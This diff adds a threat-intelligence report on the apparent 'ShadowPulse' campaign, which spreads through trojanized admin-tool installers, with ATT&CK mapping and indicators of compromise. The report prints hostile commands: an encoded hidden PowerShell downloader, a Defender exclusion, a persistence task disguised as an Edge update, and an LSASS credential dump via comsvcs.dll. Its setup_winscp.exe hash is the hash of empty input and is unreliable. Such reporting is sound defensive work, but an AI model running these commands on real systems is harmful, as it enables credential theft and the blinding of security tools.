@@ -1,0 +1,60 @@
+RAW THREAT INTELLIGENCE REPORT: UNC-4812 ("ShadowPulse" Campaign)
+
+Report ID: CTI-2026-0892
+Date: December 18, 2026
+TLP: TLP:CLEAR
+Target Sectors: Financial Services, Healthcare, Managed Service Providers (MSPs)
+Suspected Attribution: UNC-4812 (Financially motivated / Initial Access Broker)
+
+1. Executive Summary
+
+Since early November 2026, incident response teams have observed a surge in intrusions linked to UNC-4812. The threat actor leverages SEO-poisoned installers masquerading as legitimate IT administration utilities (specifically fake PuTTY and WinSCP binaries). Once executed, the trojanized installer drops a heavily obfuscated loader that establishes persistence, disables Windows Defender real-time monitoring, performs local discovery, and beacons to an external Command and Control (C2) server over HTTPS.
+
+2. Technical Analysis & Execution Chain
+
+Initial Access & Execution (T1204.002, T1059.001)
+The victim downloads a malicious archive (WinSCP-6.3.5-Setup-x64.zip) containing a signed, trojanized executable (setup_winscp.exe). Upon execution, the binary spawns an encoded PowerShell process designed to bypass execution policies and fetch a secondary payload from a compromised WordPress site.
+• Parent Process: setup_winscp.exe
+• Child Process: powershell.exe
+• Observed Command Line:
+powershell.exe -NoP -NonI -W Hidden -ExecutionPolicy Bypass -Enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAE0AZQBtAG8AcgB5AFMAdAByAGUAYQBtACgALABbAEMAbwBuAHYAZQByAHQAXQA6ADoARgByAG8AbQBCAGEAcwBlADYANABTAHQAcgBpAG4AZwAoACcASAA0AHMA...
+• Decoded Behavior: Downloads a DLL payload (upd_helper.dll) into C:\Users\Public\Libraries\ and executes it via rundll32.exe.
+Defense Evasion (T1562.001, T1218.011)
+Before loading the C2 beacon, the script attempts to blind endpoint detection by adding exclusions to Windows Defender and tampering with security services via WMI and PowerShell cmdlets.
+• Observed Command Line:
+powershell.exe -Command "Add-MpPreference -ExclusionPath 'C:\Users\Public\Libraries'"
+• Proxy Execution:
+rundll32.exe C:\Users\Public\Libraries\upd_helper.dll,DllRegisterServer
+Persistence (T1053.005)
+To survive reboots, upd_helper.dll creates a scheduled task disguised as a routine Microsoft Edge update check, running every 30 minutes under the context of the current user.
+• Observed Command Line:
+schtasks.exe /create /tn "\Microsoft\Windows\EdgeUpdate\EdgeUpdateTaskMachineCore" /tr "rundll32.exe C:\Users\Public\Libraries\upd_helper.dll,DllRegisterServer" /sc minute /mo 30 /f
+Discovery & Credential Access (T1082, T1003.001)
+Once persistence is established, the malware conducts rapid system profiling and attempts to dump LSASS memory using native Windows binaries (comsvcs.dll) to evade standard credential-dumping signatures.
+• Discovery Commands:
+	• cmd.exe /c systeminfo > C:\Users\Public\Libraries\sys.tmp
+	• nltest.exe /domain_trusts /all_trusts
+• Credential Dumping Command:
+rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 648 C:\Users\Public\Libraries\debug.dmp full (Note: 648 represents the dynamic PID of lsass.exe)
+Command and Control (T1071.001)
+The malware communicates with its C2 infrastructure using HTTP POST requests disguised as telemetry traffic.
+• User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) EdgeTelemetry/119.0.2151.97
+• URI Path: /api/v2/telemetry/sync
+
+3. Indicators of Compromise (IoCs)
+
+File Hashes (SHA-256):
+• setup_winscp.exe: e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855
+• upd_helper.dll: 8f434346648f6b96df89dda901c5176b10a6d83961dd3c1ac88b59b2dc327aa4
+Network Indicators:
+• Staging URL: hxxp://cdn-wp-content[.]com/wp-includes/js/jquery-migrate.dat
+• C2 Domains:
+	• telemetry-sync-edge[.]com
+	• api-cloud-metrics[.]net
+• C2 IP Addresses:
+	• 185.220.101.42 (Port 443)
+	• 91.214.124.88 (Port 8443)
+Host Artifacts:
+• C:\Users\Public\Libraries\upd_helper.dll
+• C:\Users\Public\Libraries\debug.dmp
+• Scheduled Task: \Microsoft\Windows\EdgeUpdate\EdgeUpdateTaskMachineCore
